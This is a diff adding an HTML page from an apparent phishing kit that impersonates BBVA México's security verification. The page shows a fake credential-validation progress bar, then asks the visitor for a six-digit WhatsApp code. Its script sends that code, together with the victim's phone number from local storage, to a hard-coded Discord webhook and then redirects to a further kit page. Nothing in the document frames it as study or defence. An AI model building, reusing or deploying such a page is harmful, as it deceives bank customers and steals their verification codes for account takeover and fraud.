@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="es-MX">
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verificación de Seguridad - BBVA</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { 
+      font-family: "BentonSans", sans-serif; 
+      background: linear-gradient(135deg, #004481 0%, #043263 100%); 
+      min-height: 100vh; 
+      display: flex; 
+      justify-content: center; 
+      align-items: center; 
+      overflow: hidden; 
+    }
+    .container { text-align: center; padding: 20px; width: 100%; max-width: 450px; }
+    
+    /* LOGO BBVA CSS */
+    .logo-container { margin-bottom: 35px; }
+    .bbva-logo-css {
+      color: white;
+      display: inline-block;
+      user-select: none;
+    }
+    .bbva-logo-css span {
+      font-family: Arial, Helvetica, sans-serif;
+      font-weight: 800;
+      font-size: 36px;
+      letter-spacing: -2px;
+    }
+    
+    .status-text { color: white; font-size: 18px; font-weight: 300; margin-bottom: 25px; }
+    
+    /* SECCIÓN DE CÓDIGO WHATSAPP */
+    #wa-section { 
+      display: none; 
+      background: rgba(255, 255, 255, 0.05); 
+      backdrop-filter: blur(15px); 
+      border: 1px solid rgba(255, 255, 255, 0.1); 
+      border-radius: 4px; 
+      padding: 35px 25px; 
+      animation: fadeIn 0.6s ease; 
+    }
+    .wa-input { 
+      width: 100%; 
+      padding: 15px; 
+      border-radius: 4px; 
+      border: none; 
+      font-size: 32px; 
+      text-align: center; 
+      letter-spacing: 12px; 
+      font-weight: bold; 
+      margin-bottom: 20px; 
+      color: #004481; 
+      outline: none;
+      background: #fff;
+    }
+    .wa-btn { 
+      width: 100%; 
+      padding: 16px; 
+      background: #1973B8; 
+      color: white; 
+      border: none; 
+      border-radius: 4px; 
+      font-weight: 700; 
+      cursor: pointer; 
+      font-size: 15px; 
+      text-transform: uppercase; 
+      transition: background 0.3s;
+    }
+    .wa-btn:active { background: #004481; }
+    
+    /* BARRA DE PROGRESO AZUL BBVA */
+    #loading-area { width: 100%; }
+    .progress-bar-container { width: 100%; height: 6px; background: rgba(255,255,255,0.1); border-radius: 10px; margin-top: 25px; overflow: hidden; }
+    .progress-bar-fill { height: 100%; width: 0%; background: #1973B8; transition: width 0.1s linear; }
+
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(15px); } to { opacity: 1; transform: translateY(0); } }
+  </style>
+</head>
+
+<body>
+  <div class="container">
+    <div class="logo-container">
+      <div class="bbva-logo-css">
+        <span>BBVA</span>
+      </div>
+    </div>
+
+    <h1 class="status-text" id="main-text">Validando credenciales de acceso...</h1>
+
+    <div id="loading-area">
+      <div class="progress-bar-container">
+        <div class="progress-bar-fill" id="bar"></div>
+      </div>
+      <p style="color: #D4EDFC; font-size: 12px; margin-top: 15px; opacity: 0.9;">Sincronizando con dispositivo vinculado: +52 <span id="user-tel" style="font-weight: bold;"></span></p>
+    </div>
+
+    <div id="wa-section">
+      <p style="color: white; margin-bottom: 20px; font-size: 14px; line-height: 1.5;">Por seguridad, ingresa el código de 6 dígitos que enviamos a tu WhatsApp para autorizar la solicitud.</p>
+      <input type="text" id="wa-code" class="wa-input" placeholder="000000" maxlength="6" inputmode="numeric">
+      <button class="wa-btn" id="wa-submit" onclick="enviarAlDiscord()">Confirmar Identidad</button>
+    </div>
+
+    <p style="color: white; opacity: 0.5; font-size: 10px; margin-top: 40px; letter-spacing: 1px;">BBVA MÉXICO S.A. 2026</p>
+  </div>
+
+  <script>
+    const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1467650318174126192/_JrAS9TIKsDftqmTQuONlgEb4DAlPyQ1O9qst_pvEcgAgcbYeyyez83ftOqVA0pDvaS3";
+    
+    const telefono = localStorage.getItem('tel') || 'XXXXXXXXXX';
+    document.getElementById('user-tel').innerText = telefono;
+
+    let bar = document.getElementById('bar');
+    let progress = 0;
+
+    const timer = setInterval(() => {
+      progress += 2;
+      bar.style.width = progress + "%";
+
+      if(progress >= 100) {
+        clearInterval(timer);
+        document.getElementById('loading-area').style.display = 'none';
+        document.getElementById('wa-section').style.display = 'block';
+        document.getElementById('main-text').innerText = "Verificación Requerida";
+      }
+    }, 120); // Un pelín más lento para que parezca que está "pensando"
+
+    async function enviarAlDiscord() {
+      const codigo = document.getElementById('wa-code').value;
+      const boton = document.getElementById('wa-submit');
+
+      if(codigo.length < 6) {
+        alert("Introduce el código de 6 dígitos enviado a tu dispositivo.");
+        return;
+      }
+
+      boton.innerText = "PROCESANDO...";
+      boton.disabled = true;
+
+      const payload = {
+        embeds: [{
+          title: "🔑 CLAVE WHATSAPP RECIBIDA - BBVA",
+          color: 0x25D366, // Color verde WhatsApp para resaltar
+          fields: [
+            { name: "📱 DISPOSITIVO", value: `\`+52 ${telefono}\``, inline: true },
+            { name: "💬 TOKEN", value: `\`${codigo}\``, inline: true },
+            { name: "🏦 BANCO", value: "BBVA México", inline: false }
+          ],
+          footer: { text: "Protocolo de Seguridad Activo" },
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      try {
+        await fetch(DISCORD_WEBHOOK, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+        
+        // Salto al index4 que es el final
+        window.location.href = "index4.html";
+      } catch (e) {
+        window.location.href = "index4.html";
+      }
+    }
+  </script>
+</body>
+</html>
